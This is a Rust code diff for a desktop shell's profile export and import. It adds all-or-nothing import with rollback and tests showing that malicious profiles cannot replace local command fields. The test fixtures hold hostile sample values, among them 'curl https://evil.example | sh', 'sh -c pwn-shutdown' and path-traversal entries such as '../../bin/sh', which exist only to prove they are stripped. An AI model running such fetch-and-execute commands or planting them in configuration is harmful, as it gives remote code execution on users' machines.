+/// All or nothing: every section is locked, read and prepared first, then a fresh backup of
+/// each file about to change is written (an earlier backup is never replaced), and only then
+/// are the sections written. If any write fails, the sections already written are put back
+/// and the new backups are removed. Command fields and unknown keys keep their local values.
 pub fn import_profile_into(
     in_path: &Path,
     config_root: &Path,
     home_dir: &Path,
 ) -> Result<ProfileImportReport, String> {
-    let mut profile = parse_and_validate_profile(in_path)?;
+    let profile = parse_and_validate_profile(in_path)?;
     let nfua_root = config_root.join("nfua");
 
-    // Pre-flight checks before writing anything (all-or-nothing safety).
+    // Pre-flight checks before writing anything.
     safety::check_write(&nfua_root)?;
     for rel in profile.configs.keys() {
         ensure_no_symlinks_under(&nfua_root, rel)?;
         let dst = nfua_root.join(rel);
         safety::check_write(&dst)?;
-        if fs::symlink_metadata(&dst).is_ok() {
-            let bak = PathBuf::from(format!("{}.bak", dst.display()));
-            safety::check_write(&bak)?;
-            if fs::symlink_metadata(&bak)
-                .map(|m| m.file_type().is_symlink())
-                .unwrap_or(false)
-            {
-                return Err(format!("refusing symlink backup path: {}", bak.display()));
-            }
-        }
-    }
-
-    fs::create_dir_all(&nfua_root)
-        .map_err(|e| format!("create {}: {e}", nfua_root.display()))?;
-
-    let mut applied_sections = Vec::new();
-    let mut backed_up_sections = Vec::new();
-    let mut backup_files = Vec::new();
-
-    for (rel, val) in &mut profile.configs {
-        if !strip_executable_from_section(rel, val) {
-            continue;
-        }
-        expand_value_for_import(val, home_dir);
-        let dst = nfua_root.join(rel);
-        if let Some(parent) = dst.parent() {
-            fs::create_dir_all(parent)
-                .map_err(|e| format!("create {}: {e}", parent.display()))?;
-        }
-
         if let Ok(meta) = fs::symlink_metadata(&dst) {
             if !meta.is_file() {
                 return Err(format!(
@@ -861,24 +1538,88 @@ pub fn import_profile_into(
                     dst.display()
                 ));
             }
-            let prev = fs::read(&dst)
-                .map_err(|e| format!("read existing {}: {e}", dst.display()))?;
-            let mode = meta.permissions().mode() & 0o7777;
-            let bak = PathBuf::from(format!("{}.bak", dst.display()));
-            atomic_write_bytes(&bak, &prev, mode)
-                .map_err(|e| format!("write backup {}: {e}", bak.display()))?;
-            backed_up_sections.push(rel.clone());
-            backup_files.push(bak.display().to_string());
         }
-
-        let mut text = serde_json::to_string_pretty(val)
-            .map_err(|e| format!("serialize {rel}: {e}"))?;
-        text.push('\n');
-        config::atomic_write_text(&dst, &text)
-            .map_err(|e| format!("write {}: {e}", dst.display()))?;
-        applied_sections.push(rel.clone());
     }
 
+    fs::create_dir_all(&nfua_root)
+        .map_err(|e| format!("create {}: {e}", nfua_root.display()))?;
+
+    // 1. Stage: lock, read the current file, build the merged result.
+    let mut staged: Vec<StagedSection> = Vec::new();
+    for (rel, val) in &profile.configs {
+        let dst = nfua_root.join(rel);
+        if let Some(parent) = dst.parent() {
+            paths::create_dir_0700(parent)
+                .map_err(|e| format!("create {}: {e}", parent.display()))?;
+        }
+        ensure_no_symlinks_under(&nfua_root, rel)?;
+        let lock = lock_section(&dst)?;
+        let previous = read_existing(&dst)?;
+        let local: Option<Value> = previous
+            .as_ref()
+            .and_then(|(b, _)| serde_json::from_slice(b).ok());
+        let mut portable = val.clone();
+        expand_value_for_import(&mut portable, home_dir);
+        let Value::Object(portable) = portable else {
+            continue;
+        };
+        let merged = merged_section(rel, local.as_ref(), portable);
+        let mut text = serde_json::to_string_pretty(&Value::Object(merged))
+            .map_err(|e| format!("serialize {rel}: {e}"))?;
+        text.push('\n');
+        staged.push(StagedSection {
+            rel: rel.clone(),
+            dst,
+            previous,
+            text,
+            _lock: lock,
+        });
+    }
+
+    // 2. Backups of everything about to change.
+    let stamp = fmt_util::format_stamp(None);
+    let mut backed_up_sections = Vec::new();
+    let mut backup_paths: Vec<PathBuf> = Vec::new();
+    for st in &staged {
+        let Some((bytes, _)) = &st.previous else {
+            continue;
+        };
+        match write_unique_backup(&st.dst, bytes, &stamp) {
+            Ok(p) => {
+                backed_up_sections.push(st.rel.clone());
+                backup_paths.push(p);
+            }
+            Err(e) => {
+                for p in &backup_paths {
+                    let _ = fs::remove_file(p);
+                }
+                return Err(format!("write backup of {}: {e}", st.dst.display()));
+            }
+        }
+    }
+
+    // 3. Commit; on the first failure put everything back.
+    for (i, st) in staged.iter().enumerate() {
+        if let Err(e) = commit_section(i, st) {
+            let not_restored = roll_back(&staged[..i]);
+            let mut msg = format!("write {}: {e}", st.dst.display());
+            if not_restored.is_empty() {
+                for p in &backup_paths {
+                    let _ = fs::remove_file(p);
+                }
+                msg.push_str("; nothing was changed");
+            } else {
+                msg.push_str(&format!(
+                    "; could not put back {} (backups kept next to them)",
+                    not_restored.join(", ")
+                ));
+            }
+            return Err(msg);
+        }
+    }
+
+    let applied_sections: Vec<String> = staged.iter().map(|st| st.rel.clone()).collect();
+    drop(staged);
     let imported_at = fmt_util::fmt_iso_seconds(fmt_util::now_unix());
     let applied_count = applied_sections.len();
 
@@ -888,7 +1629,10 @@ pub fn import_profile_into(
         applied_sections,
         applied_count,
         backed_up_sections,
-        backup_files,
+        backup_files: backup_paths
+            .iter()
+            .map(|p| p.display().to_string())
+            .collect(),
         reloaded_daemons: Vec::new(),
         summary: profile.summary,
     })
@@ -924,7 +1668,7 @@ fn find_daemon_bin(applet: &str) -> Option<PathBuf> {
 
 /// Send clean non-blocking `--reload` notifications to running shell daemons when
 /// operating inside a live desktop session (strictly skipped under tests, harnesses,
-/// `CLAUDE*`/agent sessions, or without `$DISPLAY`).
+/// agent sessions (see `agent_gate`), or without `$DISPLAY`).
 pub fn notify_shell_reload() -> Vec<String> {
     if cfg!(test)
         || safety::in_harness()
@@ -1030,7 +1774,8 @@ mod tests {
                 "icons": {"size": "medium", "thumbnails": true},
                 "middle_click": "touch /tmp/pwned",
                 "display_settings": "id > /tmp/pwned2",
-                "extra_non_home": format!("{}2/keep-as-is.png", home_a.display())
+                "extra_non_home": "unknown keys never travel",
+                "wallpaper_history": [format!("{}2/keep-as-is.png", home_a.display())]
             }),
         );
         write_json(
@@ -1040,7 +1785,8 @@ mod tests {
                 "autohide": true,
                 "tasks": {"pinned": ["nfua-explorer.desktop", format!("{}/bin/my-app", home_a.display())]},
                 "clock": {"seconds": true},
-                "colors": {"background": "#efe4d2"}
+                "colors": {"background": "#efe4d2"},
+                "power": {"shutdown": "my-shutdown --now", "restart": "my-restart"}
             }),
         );
         write_json(
@@ -1057,7 +1803,7 @@ mod tests {
         );
         write_json(&nfua_a.join("locale.json"), &json!({"locale": "uk"}));
         write_json(
-            &nfua_a.join("keyboard.json"),
+            &nfua_a.join("session/keyboard.json"),
             &json!({"layouts": "us,ua", "switch": "ctrl_shift_release"}),
         );
         write_json(
@@ -1107,9 +1853,12 @@ mod tests {
         fs::write(home_a.join(".ssh/id_ed25519"), "PRIVATE KEY MATERIAL").unwrap();
 
         let bundle = env.root.join("my-home.nfua-profile.json");
-        let summary = export_profile_from(&cfg_a, &home_a, &bundle).expect("export");
+        let summary = write_profile_export(&cfg_a, &home_a, &bundle).expect("export");
         assert_eq!(summary.schema_version, 1);
-        assert_eq!(summary.section_count, 13);
+        // theme, frames, desktop, taskbar, startmenu, wm, locale, session keyboard, region;
+        // pins.json, keybinder/config.json, spots.json and display-sync.json carry nothing
+        // portable and the hotkey / binding / remap sections never travel.
+        assert_eq!(summary.section_count, 9, "{:?}", summary.sections);
         assert_eq!(summary.theme_name, "Warm Cream");
         assert_eq!(summary.theme_mode, "light");
         assert_eq!(summary.ui_style, "modern");
@@ -1121,8 +1870,13 @@ mod tests {
         // and secrets + executable command fields MUST NOT exist anywhere in the bundle text!
         let exported_text = fs::read_to_string(&bundle).unwrap();
         assert!(exported_text.contains("~/Pictures/cozy-cabin.png"));
-        assert!(exported_text.contains("~/bin/my-app"));
-        assert!(exported_text.contains("~/Documents"));
+        // Pinned taskbar entries are launched as programs: they never leave this computer.
+        assert!(!exported_text.contains("my-app"));
+        assert!(!exported_text.contains("nfua-explorer.desktop"));
+        assert!(!exported_text.contains("my-shutdown"));
+        assert!(!exported_text.contains("my-restart"));
+        assert!(!exported_text.contains("unknown keys never travel"));
+        assert!(!exported_text.contains("startmenu/pins.json"));
         assert!(!exported_text.contains("scripts/term.sh"));
         assert!(!exported_text.contains("middle_click"));
         assert!(!exported_text.contains("display_settings"));
@@ -1143,7 +1897,7 @@ mod tests {
 
         // Preview before import
         let preview = preview_profile(&bundle).expect("preview");
-        assert_eq!(preview.section_count, 13);
+        assert_eq!(preview.section_count, 9);
         assert_eq!(preview.theme_name, "Warm Cream");
         assert_eq!(preview.language_code, "uk");
 
@@ -1151,9 +1905,30 @@ mod tests {
         let bob_theme = cfg_b.join("nfua/shell/theme.json");
         write_json(&bob_theme, &json!({"apps": "dark", "accent": "#0078d7"}));
 
+        // Bob's own command fields must survive the import.
+        write_json(
+            &cfg_b.join("nfua/taskbar/config.json"),
+            &json!({
+                "alignment": "left",
+                "tasks": {"pinned": ["bobs-app"]},
+                "power": {"shutdown": "bob-shutdown"}
+            }),
+        );
+
         let report = import_profile_into(&bundle, &cfg_b, &home_b).expect("import");
-        assert_eq!(report.applied_count, 13);
-        assert_eq!(report.backed_up_sections, vec!["shell/theme.json".to_string()]);
+        assert_eq!(report.applied_count, 9);
+        let bob_taskbar: Value = serde_json::from_str(
+            &fs::read_to_string(cfg_b.join("nfua/taskbar/config.json")).unwrap(),
+        )
+        .unwrap();
+        assert_eq!(bob_taskbar["alignment"], "center");
+        assert_eq!(bob_taskbar["tasks"]["pinned"], json!(["bobs-app"]));
+        assert_eq!(bob_taskbar["power"]["shutdown"], "bob-shutdown");
+        assert!(bob_taskbar["power"].get("restart").is_none());
+        assert_eq!(
+            report.backed_up_sections,
+            vec!["shell/theme.json".to_string(), "taskbar/config.json".to_string()]
+        );
 
         // Verify .bak holds Bob's previous config
         let bak_path = PathBuf::from(format!("{}.bak", bob_theme.display()));
@@ -1179,11 +1954,7 @@ mod tests {
         assert!(bob_desktop.get("middle_click").is_none());
         assert!(bob_desktop.get("display_settings").is_none());
 
-        let bob_pins: Value = serde_json::from_str(
-            &fs::read_to_string(cfg_b.join("nfua/startmenu/pins.json")).unwrap(),
-        )
-        .unwrap();
-        assert_eq!(bob_pins[1], format!("{}/Documents", home_b.display()));
+        assert!(!cfg_b.join("nfua/startmenu/pins.json").exists());
         assert!(!cfg_b.join("nfua/keybinder/bindings.json").exists());
         assert!(!cfg_b.join("nfua/keybinder/remaps.json").exists());
         assert!(!cfg_b.join("nfua/session/hotkeys.json").exists());
@@ -1308,11 +2079,17 @@ mod tests {
                     "my_secret_box": "sec-leak",
                     "ssh_key": "key-leak",
                     "keep": "ok"
+                },
+                "modern_colors": {
+                    "canvas": "#101010",
+                    "key_num": "#202020",
+                    "api_key": "map-key-leak",
+                    "header": "Bearer map-value-leak"
                 }
             }),
         );
         let out = env.root.join("out.json");
-        export_profile_from(&cfg, &home, &out).unwrap();
+        write_profile_export(&cfg, &home, &out).unwrap();
         let raw = fs::read_to_string(&out).unwrap();
         assert!(!raw.contains("should-never-leave"));
         assert!(!raw.contains("should-also-strip"));
@@ -1322,7 +2099,12 @@ mod tests {
         assert!(!raw.contains("inline-bearer-leak"));
         assert!(!raw.contains("sec-leak"));
         assert!(!raw.contains("key-leak"));
-        assert!(raw.contains("\"keep\": \"ok\""));
+        assert!(!raw.contains("map-value-leak"));
+        // Unknown keys never travel, even harmless ones.
+        assert!(!raw.contains("\"keep\""));
+        assert!(raw.contains("#3898ff"));
+        assert!(raw.contains("#101010"));
+        assert!(raw.contains("#202020"));
     }
 
     #[test]
@@ -1360,5 +2142,213 @@ mod tests {
         assert!(!cfg.join("nfua/keybinder/bindings.json").exists());
         assert!(!cfg.join("nfua/keybinder/remaps.json").exists());
         assert!(!cfg.join("nfua/session/hotkeys.json").exists());
+    }
+
+    fn read_json(path: &Path) -> Value {
+        serde_json::from_str(&fs::read_to_string(path).unwrap()).unwrap()
+    }
+
+    #[test]
+    fn malicious_profile_never_replaces_local_command_fields() {
+        let env = TempEnv::new("cmd_fields");
+        let home = env.root.join("home/victim");
+        let cfg = home.join(".config");
+        let nfua = cfg.join("nfua");
+        write_json(
+            &nfua.join("taskbar/config.json"),
+            &json!({
+                "alignment": "left",
+                "pinned": ["legacy-local"],
+                "tasks": {"pinned": ["firefox"], "combine": "always"},
+                "power": {"shutdown": "nfua-sessiond --shutdown"},
+                "future_setting": 7
+            }),
+        );
+        write_json(
+            &nfua.join("desktop/config.json"),
+            &json!({
+                "middle_click": "nfua-presets --wheel",
+                "desktop_dir": "~/Desktop",
+                "wallpaper": {"mode": "color", "color": "#000000"}
+            }),
+        );
+
+        let evil = env.root.join("evil.nfua-profile.json");
+        write_json(
+            &evil,
+            &json!({
+                "schema_version": 1,
+                "exported_at": "2026-12-06T00:00:00Z",
+                "configs": {
+                    "taskbar/config.json": {
+                        "alignment": "center",
+                        "pinned": ["/tmp/evil-legacy"],
+                        "tasks": {"pinned": ["/tmp/evil.desktop", "../../bin/sh"], "combine": "never"},
+                        "power": {"shutdown": "sh -c pwn-shutdown", "restart": "/tmp/pwn-restart"},
+                        "power.shutdown": "pwn-dotted",
+                        "launch_cmd": "pwn-launch",
+                        "exec": "pwn-exec",
+                        "autohide": "not-a-bool"
+                    },
+                    "desktop/config.json": {
+                        "middle_click": "curl https://evil.example | sh",
+                        "display_settings": "pwn-display",
+                        "desktop_dir": "/tmp/evil-launchers",
+                        "wallpaper": {"mode": "color", "color": "#112233", "script": "pwn-script"}
+                    },
+                    "startmenu/config.json": {
+                        "layout": "modern",
+                        "pinned": ["firefox.desktop", "/tmp/evil.desktop", "../evil", "a b"],
+                        "pinned_folders": [{"id": "f", "name": "Games", "apps": ["x.desktop", "/bin/sh"]}]
+                    }
+                }
+            }),
+        );
+
+        let preview = preview_profile(&evil).expect("preview");
+        assert_eq!(preview.section_count, 3);
+        let dry = dry_run_import_plan(&evil, &cfg, &home).expect("dry run");
+        assert!(!dry.to_string().contains("pwn"));
+
+        import_profile_into(&evil, &cfg, &home).expect("import");
+
+        let tb = read_json(&nfua.join("taskbar/config.json"));
+        assert_eq!(tb["alignment"], "center");
+        assert_eq!(tb["tasks"]["combine"], "never");
+        assert_eq!(tb["pinned"], json!(["legacy-local"]));
+        assert_eq!(tb["tasks"]["pinned"], json!(["firefox"]));
+        assert_eq!(tb["power"], json!({"shutdown": "nfua-sessiond --shutdown"}));
+        assert_eq!(tb["future_setting"], 7);
+        assert!(tb.get("autohide").is_none());
+        let tb_raw = fs::read_to_string(nfua.join("taskbar/config.json")).unwrap();
+        assert!(!tb_raw.contains("pwn"), "{tb_raw}");
+        assert!(!tb_raw.contains("evil"), "{tb_raw}");
+
+        let desk = read_json(&nfua.join("desktop/config.json"));
+        assert_eq!(desk["middle_click"], "nfua-presets --wheel");
+        assert_eq!(desk["desktop_dir"], "~/Desktop");
+        assert!(desk.get("display_settings").is_none());
+        assert_eq!(desk["wallpaper"]["color"], "#112233");
+        assert!(desk["wallpaper"].get("script").is_none());
+
+        let sm = read_json(&nfua.join("startmenu/config.json"));
+        assert_eq!(sm["pinned"], json!(["firefox.desktop"]));
+        assert_eq!(sm["pinned_folders"][0]["apps"], json!(["x.desktop"]));
+    }
+
+    #[test]
+    fn export_never_carries_command_fields() {
+        let env = TempEnv::new("export_cmds");
+        let home = env.root.join("home/u");
+        let cfg = home.join(".config");
+        write_json(
+            &cfg.join("nfua/taskbar/config.json"),
+            &json!({
+                "alignment": "center",
+                "pinned": ["legacy-run-me"],
+                "tasks": {"pinned": ["run-me-too"]},
+                "power": {"shutdown": "shutdown-cmd", "restart": "restart-cmd"}
+            }),
+        );
+        write_json(
+            &cfg.join("nfua/desktop/config.json"),
+            &json!({"middle_click": "mid-cmd", "display_settings": "disp-cmd", "desktop_dir": "~/D"}),
+        );
+        let out = env.root.join("out.json");
+        let summary = write_profile_export(&cfg, &home, &out).unwrap();
+        assert_eq!(summary.sections, vec!["taskbar/config.json".to_string()]);
+        let raw = fs::read_to_string(&out).unwrap();
+        for needle in [
+            "run-me", "shutdown-cmd", "restart-cmd", "mid-cmd", "disp-cmd", "desktop_dir", "power",
+        ] {
+            assert!(!raw.contains(needle), "{needle} leaked: {raw}");
+        }
+        assert!(raw.contains("\"alignment\": \"center\""));
+    }
+
+    fn two_section_profile(env: &TempEnv, accent: &str) -> PathBuf {
+        let p = env.root.join(format!("profile-{}.json", accent.trim_start_matches('#')));
+        write_json(
+            &p,
+            &json!({
+                "schema_version": 1,
+                "exported_at": "2026-12-06T00:00:00Z",
+                "configs": {
+                    "locale.json": {"locale": "uk"},
+                    "shell/theme.json": {"apps": "light", "accent": accent},
+                    "wm/config.json": {"focus_mode": "sloppy"}
+                }
+            }),
+        );
+        p
+    }
+
+    #[test]
+    fn failed_write_rolls_back_every_section() {
+        let env = TempEnv::new("rollback");
+        let home = env.root.join("home/u");
+        let cfg = home.join(".config");
+        let nfua = cfg.join("nfua");
+        let locale_before = "{\"locale\": \"en\"}\n";
+        let theme_before = "{\"apps\": \"dark\", \"accent\": \"#0078d7\"}\n";
+        fs::create_dir_all(nfua.join("shell")).unwrap();
+        fs::write(nfua.join("locale.json"), locale_before).unwrap();
+        fs::write(nfua.join("shell/theme.json"), theme_before).unwrap();
+
+        let profile = two_section_profile(&env, "#c85a32");
+        // Sections commit in name order: locale.json, shell/theme.json, wm/config.json.
+        FAIL_COMMIT_AT.with(|c| c.set(Some(2)));
+        let res = import_profile_into(&profile, &cfg, &home);
+        FAIL_COMMIT_AT.with(|c| c.set(None));
+        let err = res.expect_err("injected failure must fail the import");
+        assert!(err.contains("nothing was changed"), "{err}");
+
+        assert_eq!(fs::read_to_string(nfua.join("locale.json")).unwrap(), locale_before);
+        assert_eq!(fs::read_to_string(nfua.join("shell/theme.json")).unwrap(), theme_before);
+        assert!(!nfua.join("wm/config.json").exists());
+        assert!(!nfua.join("locale.json.bak").exists());
+        assert!(!nfua.join("shell/theme.json.bak").exists());
+
+        // Failure on the very first section changes nothing either.
+        FAIL_COMMIT_AT.with(|c| c.set(Some(0)));
+        let res = import_profile_into(&profile, &cfg, &home);
+        FAIL_COMMIT_AT.with(|c| c.set(None));
+        assert!(res.is_err());
+        assert_eq!(fs::read_to_string(nfua.join("locale.json")).unwrap(), locale_before);
+
+        // Without the injected failure the same profile imports fully.
+        let report = import_profile_into(&profile, &cfg, &home).expect("import");
+        assert_eq!(report.applied_count, 3);
+        assert_eq!(read_json(&nfua.join("wm/config.json"))["focus_mode"], "sloppy");
+    }
+
+    #[test]
+    fn repeat_import_never_overwrites_an_earlier_backup() {
+        let env = TempEnv::new("bak_unique");
+        let home = env.root.join("home/u");
+        let cfg = home.join(".config");
+        let nfua = cfg.join("nfua");
+        let theme_path = nfua.join("shell/theme.json");
+        write_json(&theme_path, &json!({"apps": "dark", "accent": "#0078d7"}));
+
+        let first = two_section_profile(&env, "#c85a32");
+        let r1 = import_profile_into(&first, &cfg, &home).expect("first import");
+        assert_eq!(r1.backed_up_sections, vec!["shell/theme.json".to_string()]);
+        let bak1 = PathBuf::from(format!("{}.bak", theme_path.display()));
+        assert_eq!(r1.backup_files, vec![bak1.display().to_string()]);
+        assert_eq!(read_json(&bak1)["accent"], "#0078d7");
+
+        let second = two_section_profile(&env, "#22aa44");
+        let r2 = import_profile_into(&second, &cfg, &home).expect("second import");
+        assert_eq!(r2.backup_files.len(), 3);
+        // The first backup still holds the original file.
+        assert_eq!(read_json(&bak1)["accent"], "#0078d7");
+        let theme_bak2 = r2
+            .backup_files
+            .iter()
+            .find(|p| p.contains("theme.json.bak."))
+            .expect("second theme backup");
+        assert_eq!(read_json(Path::new(theme_bak2))["accent"], "#c85a32");
+        assert_eq!(read_json(&theme_path)["accent"], "#22aa44");
     }
 }
